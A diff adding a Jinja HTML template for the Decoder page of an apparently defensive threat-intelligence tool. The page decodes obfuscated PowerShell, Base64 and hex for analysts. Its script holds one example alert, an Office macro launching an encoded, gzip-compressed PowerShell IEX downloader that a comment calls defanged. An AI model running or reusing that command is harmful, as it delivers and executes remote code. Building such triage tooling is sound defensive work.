@@ -1,0 +1,83 @@
+{% extends "_layout.html" %}
+
+{% block title %}Decoder · OpenSightCTI{% endblock %}
+
+{% block content %}
+    <section class="query-panel" aria-label="Paste encoded content">
+        <div class="panel-title">Decoder</div>
+        <form method="POST" action="/soc/decode" id="decode-form">
+            <textarea name="text" id="decode-text" class="extract-textarea" style="min-height: 150px;" spellcheck="false" required
+                      placeholder="Paste a command line, script or alert with encoded content: PowerShell -Enc, Base64, hex, %-encoding, 'ht'+'tp' concatenation…">{{ text }}</textarea>
+            <div class="form-row" style="margin-top: 10px; align-items: center;">
+                <button type="submit" class="btn-primary">Decode</button>
+                <button type="button" class="btn-secondary" onclick="loadExample()">Try an example</button>
+            </div>
+        </form>
+        <div class="query-hint">
+            Text processing only: nothing is executed, downloaded or stored. Nested layers (Base64 inside Base64, compressed payloads)
+            are followed automatically. Alert Triage runs this too, so hidden indicators get a verdict there.
+        </div>
+    </section>
+
+    {% if d %}
+        <main class="workbench-card">
+            <section class="card-section">
+                {% if d.layers or d.behaviours %}
+                    <div class="table-toolbar">
+                        <div class="query-hint" style="margin: 0;">
+                            {{ d.layers | length }} decoded piece{{ '' if d.layers | length == 1 else 's' }}{% if d.layers %}, up to {{ d.layers | map(attribute='depth') | max }} layer{{ '' if d.layers | map(attribute='depth') | max == 1 else 's' }} deep{% endif %}
+                            · {{ d.behaviours | length }} behaviour{{ '' if d.behaviours | length == 1 else 's' }} flagged
+                        </div>
+                        <form method="POST" action="/soc/triage" style="margin: 0;">
+                            <input type="hidden" name="text" value="{{ text }}">
+                            <button type="submit" class="btn-primary" style="height: 32px;"
+                                    title="Get a verdict for every indicator, including the ones that were hidden">Triage the indicators</button>
+                        </form>
+                    </div>
+                {% else %}
+                    <p class="query-hint">Nothing encoded found. Recognised: PowerShell -EncodedCommand, Base64 (40+ characters, or inside
+                        FromBase64String), gzip/deflate inside Base64, \x hex escapes, plain hex, %-encoding, string concatenation and
+                        backtick/caret escapes.</p>
+                {% endif %}
+            </section>
+            {% if d.layers or d.behaviours %}
+                {% set collapse_layers = false %}
+                {% include "_decoded.html" %}
+            {% endif %}
+        </main>
+    {% else %}
+        <section class="welcome" style="margin-top: 0;">
+            <div class="welcome-grid">
+                <div class="welcome-card">
+                    <span class="welcome-icon wi-blue" aria-hidden="true">1</span>
+                    <span class="welcome-card-title">Attackers hide their commands</span>
+                    <span class="welcome-card-desc">An EDR alert often shows only <code>powershell -Enc SQBFAFgA…</code>. The download URL is inside that blob, out of sight of filters.</span>
+                </div>
+                <div class="welcome-card">
+                    <span class="welcome-icon wi-amber" aria-hidden="true">2</span>
+                    <span class="welcome-card-title">Peel back every layer</span>
+                    <span class="welcome-card-desc">Each layer is decoded in turn (Base64, UTF-16, gzip, hex…) until readable text appears, and every step is shown.</span>
+                </div>
+                <div class="welcome-card">
+                    <span class="welcome-icon wi-green" aria-hidden="true">3</span>
+                    <span class="welcome-card-title">See what it does</span>
+                    <span class="welcome-card-desc">Download-and-run, hidden windows, persistence, Defender tampering: flagged in plain words and mapped to MITRE ATT&amp;CK.</span>
+                </div>
+            </div>
+        </section>
+    {% endif %}
+{% endblock %}
+
+{% block scripts %}
+<script src="{{ url_for('static', filename='js/sections.js') }}"></script>
+<script>
+    // A harmless training sample: a Word macro launching PowerShell with an encoded, gzip-compressed downloader (defanged URL).
+    const EXAMPLE = 'ParentImage: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\n'
+        + 'CommandLine: powershell.exe -NoP -w 1 -ep bypass -ec '
+        + 'SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAASQBPAC4AUwB0AHIAZQBhAG0AUgBlAGEAZABlAHIAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAASQBPAC4AQwBvAG0AcAByAGUAcwBzAGkAbwBuAC4ARwB6AGkAcABTAHQAcgBlAGEAbQAoAFsASQBPAC4ATQBlAG0AbwByAHkAUwB0AHIAZQBhAG0AXQBbAEMAbwBuAHYAZQByAHQAXQA6ADoARgByAG8AbQBCAGEAcwBlADYANABTAHQAcgBpAG4AZwAoACcASAA0AHMASQBBAEEAQQBBAEEAQQBBAEMALwAzAFcATwBzAFEANgBDAE0AQgBRAEEAZgArAFUATgBKAEcAaQBpAHIAWQBKAGQASQBFADQAUQBSAHoAQQB4AHgAawBFAGMANABQAEUAQwAxAGEAWQBsAGIAUgBIADgAZQAxAGsAYwBYAGUAOQB5AHkAUQBWADQATABHAGoAYQBsAHMAMgBUADAARQBOAEIAbgB0ADIAbwB5AFoAUQBrADcAZABNAEEAVwBXADQAbQByAFUAegBkAG4AcQBTAGkAVgBkAGoAUAA4ADUAQgB3AGYAaABCAHMATAB3AFMATABkAHUATABPAEgAbABFAGMAOAAzAEYAbwBHAGMAMABVAGIAcwBJAHMAcQBhADYATwByAEsAdgBPAFkANgBNAGsAVgBqACsAegBUAGgAMwAyAHYAbgBZAHYAQgB4AHcAdAAxAFoANgBBAGUAdwAyAGwAcAB0AHoASwBOADEAMAArAEcAaABkAGcANABVADgAUAAzAEMARwBZADUAYQBRAHoAKwBnAHQATABIAGcAKwB3AHMAZwBBAEEAQQBBAD0APQAnACkALABbAEkATwAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgBNAG8AZABlAF0AOgA6AEQAZQBjAG8AbQBwAHIAZQBzAHMAKQApACkALgBSAGUAYQBkAFQAbwBFAG4AZAAoACkA';
+    function loadExample() {
+        document.getElementById('decode-text').value = EXAMPLE;
+        document.getElementById('decode-form').requestSubmit();
+    }
+</script>
+{% endblock %}
